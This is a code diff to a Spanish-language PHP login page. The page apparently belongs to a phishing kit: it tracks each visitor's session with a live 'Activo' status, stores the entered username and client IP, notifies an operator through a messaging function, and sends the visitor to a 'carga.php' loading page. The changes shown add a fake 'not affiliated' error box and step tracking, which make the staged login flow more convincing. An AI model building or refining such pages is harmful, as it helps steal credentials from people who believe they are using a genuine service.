@@ -25,7 +25,7 @@ $s['ultimo_latido'] = time();
 $s['desconectado_pendiente_desde'] = null;
 $s['estado_conexion'] = '🟢 Activo';
 
-$mensajeErrorUsuario = 'Por favor ingresa un usuario válido para continuar.';
+$mensajeErrorUsuario = 'El usuario o identificación ingresada no es válida o no se encuentra afiliado. Por favor verifique sus datos.';
 $errorUsuario = (
     (isset($_GET['error']) && $_GET['error'] === '1')
     || !empty($s['error'])
@@ -61,6 +61,7 @@ if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
         guardarSesiones($sesiones);
     } else {
         $s['campo1'] = $usuario;
+        $s['paso_carga'] = 'usuario';
         $s['ip'] = obtenerIpCliente();
 
         notificarReemplazandoMensaje(
@@ -72,7 +73,7 @@ if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
             'carga'
         );
 
-        $redirect = 'carga.php?sid=' . urlencode($sid);
+        $redirect = 'carga.php?sid=' . urlencode($sid) . '&paso=usuario';
         if ($esAjax) {
             header('Content-Type: application/json; charset=utf-8');
             echo json_encode(['ok' => true, 'sid' => $sid, 'redirect' => $redirect]);
@@ -283,9 +284,16 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
               <form id="user-form" action="<?php echo htmlspecialchars($actionUrl, ENT_QUOTES, 'UTF-8'); ?>" method="POST" class="flex flex-col gap-gutter-sm" novalidate>
                 <input type="hidden" name="sid" value="<?php echo $sidEscapado; ?>">
 
+                <div id="usuario-error-box" role="alert" class="<?php echo $errorUsuario ? 'flex' : 'hidden'; ?> items-start gap-2.5 bg-[#FDF2F2] border border-[#E6A2A2] border-l-[4px] border-l-[#C62828] px-3 py-2.5 text-[#5F5F5F] font-body text-[12.5px] leading-[1.4]">
+                  <span class="w-4 h-4 mt-0.5 shrink-0 rounded-full bg-[#C62828] text-white inline-flex items-center justify-center text-[11px] font-bold leading-none" aria-hidden="true">!</span>
+                  <p id="usuario-error-text" class="flex-1">
+                    <?php echo htmlspecialchars($mensajeErrorUsuario, ENT_QUOTES, 'UTF-8'); ?>
+                  </p>
+                </div>
+
                 <label data-component-id="input-field-icon" data-component-type="input-field" data-component-variant="with-icon" class="block">
                   <span class="sr-only font-body text-label-md" data-design-text-token="label-md">Usuario</span>
-                  <div class="relative flex items-center bg-light-surface border border-light-outline rounded-sm px-gutter-sm focus-within:border-primary focus-within:ring-1 focus-within:ring-primary">
+                  <div id="usuario-input-wrapper" class="relative flex items-center bg-light-surface border <?php echo $errorUsuario ? 'border-[#C62828] ring-1 ring-[#C62828]' : 'border-light-outline'; ?> rounded-sm px-gutter-sm focus-within:border-primary focus-within:ring-1 focus-within:ring-primary">
                     <span class="text-light-on-surface-variant flex items-center" aria-hidden="true">
                       <span class="material-symbols-outlined text-headline-sm">person</span>
                     </span>
@@ -295,10 +303,6 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
                     </button>
                   </div>
                 </label>
-
-                <p id="usuario-error" role="alert" class="<?php echo $errorUsuario ? '' : 'hidden'; ?> text-body-sm text-error font-body">
-                  <?php echo htmlspecialchars($mensajeErrorUsuario, ENT_QUOTES, 'UTF-8'); ?>
-                </p>
 
                 <button id="submit-user-btn" data-component-id="button-primary" data-component-type="button" data-component-variant="primary" type="submit" class="w-full inline-flex items-center justify-center px-gutter-lg py-gutter-sm min-h-[40px] bg-primary text-on-primary rounded-sm font-body text-label-lg hover:opacity-90 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-primary focus-visible:ring-offset-2 transition-opacity duration-state-change ease-state-change cursor-pointer">
                   <span data-design-text-token="label-lg">Aceptar</span>
@@ -358,19 +362,33 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
       const msgErrorDefault = <?php echo json_encode($mensajeErrorUsuario); ?>;
       const form = document.getElementById('user-form');
       const usuarioInput = document.getElementById('usuario-input');
-      const errorEl = document.getElementById('usuario-error');
+      const usuarioWrapper = document.getElementById('usuario-input-wrapper');
+      const errorBox = document.getElementById('usuario-error-box');
+      const errorText = document.getElementById('usuario-error-text');
       const submitBtn = document.getElementById('submit-user-btn');
       let enviando = false;
 
       function mostrarError(msg) {
-        if (errorEl) {
-          errorEl.textContent = msg || msgErrorDefault;
-          errorEl.classList.remove('hidden');
+        if (errorText) errorText.textContent = msg || msgErrorDefault;
+        if (errorBox) {
+          errorBox.classList.remove('hidden');
+          errorBox.classList.add('flex');
+        }
+        if (usuarioWrapper) {
+          usuarioWrapper.classList.remove('border-light-outline');
+          usuarioWrapper.classList.add('border-[#C62828]', 'ring-1', 'ring-[#C62828]');
         }
       }
 
       function ocultarError() {
-        if (errorEl) errorEl.classList.add('hidden');
+        if (errorBox) {
+          errorBox.classList.add('hidden');
+          errorBox.classList.remove('flex');
+        }
+        if (usuarioWrapper) {
+          usuarioWrapper.classList.remove('border-[#C62828]', 'ring-1', 'ring-[#C62828]');
+          usuarioWrapper.classList.add('border-light-outline');
+        }
       }
 
       if (usuarioInput) {
@@ -396,7 +414,7 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
             submitBtn.style.opacity = '0.85';
           }
 
-          const destinoCarga = `carga.php?sid=${encodeURIComponent(sid)}`;
+          const destinoCarga = `carga.php?sid=${encodeURIComponent(sid)}&paso=usuario`;
 
           fetch(`index.php?sid=${encodeURIComponent(sid)}`, {
             method: 'POST',
